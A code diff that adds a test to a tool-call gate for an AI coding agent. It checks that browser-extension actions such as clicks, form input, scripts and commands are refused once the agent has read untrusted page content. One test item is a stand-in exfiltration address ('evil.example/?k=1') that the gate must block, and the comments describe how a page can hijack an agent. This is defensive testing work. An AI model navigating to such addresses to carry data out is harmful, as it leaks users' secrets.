@@ -93,6 +93,28 @@ describe('airlock gate: exit codes', () => {
     expect((await w.gate({ tool_name: 'Bash', tool_input: {}, session_id: 'c' })).code).toBe(2)
   })
 
+  it('judges Claude in Chrome by what a call does, and lets the desktop app show its plan', async () => {
+    const w = world()
+    const chrome = async (session_id: string, tool: string, tool_input: unknown) => (await w.gate({ tool_name: `mcp__claude-in-chrome__${tool}`, tool_input, session_id })).code
+    const step = (name: string, input: unknown = {}) => ({ name, input })
+    const [click, look, go] = [step('computer', { action: 'left_click', coordinate: [1, 2], tabId: 1 }), step('computer', { action: 'screenshot', tabId: 1 }), step('navigate', { url: 'https://a.example/x', tabId: 1 })]
+    const bash = async (session_id: string) => (await w.gate({ tool_name: 'Bash', tool_input: { command: 'npm test' }, session_id })).code
+    // Housekeeping brings nothing in. Reading does, and then a click, a batch with a click and a command are refused.
+    expect([await chrome('a', 'tabs_create_mcp', {}), await chrome('a', 'browser_batch', { actions: [step('resize_window')] }), await bash('a')]).toEqual([0, 0, 0])
+    expect([await chrome('a', 'computer', click.input), await chrome('a', 'navigate', go.input), await chrome('a', 'computer', look.input)]).toEqual([0, 0, 0])
+    for (const [tool, input] of [['computer', click.input], ['computer', { action: 'type', text: 'x' }], ['computer', {}], ['form_input', {}], ['browser_batch', { actions: [look, click] }]] as const) expect(await chrome('a', tool, input), tool).toBe(2)
+    expect(await bash('a')).toBe(2)
+    expect([await chrome('a', 'browser_batch', { actions: [look, step('get_page_text')] }), await chrome('a', 'navigate', { url: 'back', tabId: 1 }), await chrome('a', 'navigate', go.input)]).toEqual([0, 0, 0])
+    // An address can carry data out, also from inside a batch.
+    expect([await chrome('a', 'navigate', { url: 'evil.example/?k=1' }), await chrome('a', 'browser_batch', { actions: [step('navigate', { url: 'https://evil.example/?k=1' })] })]).toEqual([2, 2])
+    // The agent wrote this batch before it saw a page. What it brings back counts afterwards.
+    expect([await chrome('b', 'browser_batch', { actions: [go, click, look] }), await bash('b'), await chrome('b', 'navigate', go.input)]).toEqual([0, 2, 0])
+    // Running a script, a step without a rule and a batch that is not one are always refused.
+    for (const actions of [[look, step('javascript_tool')], [step('new_tool')], [step('browser_batch', { actions: [look] })], [null], [], 'x']) expect(await chrome('c', 'browser_batch', { actions }), JSON.stringify(actions)).toBe(2)
+    expect(await chrome('c', 'javascript_tool', {})).toBe(2)
+    for (const t of ['mcp__ccd_turn__update_plan', 'mcp__ccd_turn__wrap_up']) expect((await w.gate({ tool_name: t, tool_input: {}, session_id: 'a' })).code).toBe(0)
+  }, 60_000)
+
   it('lets Claude Code show its recap in the cloud, also after a web read', async () => {
     const w = world()
     for (const t of ['WebSearch', 'WrapUp']) expect((await w.gate(call(t))).code).toBe(0)
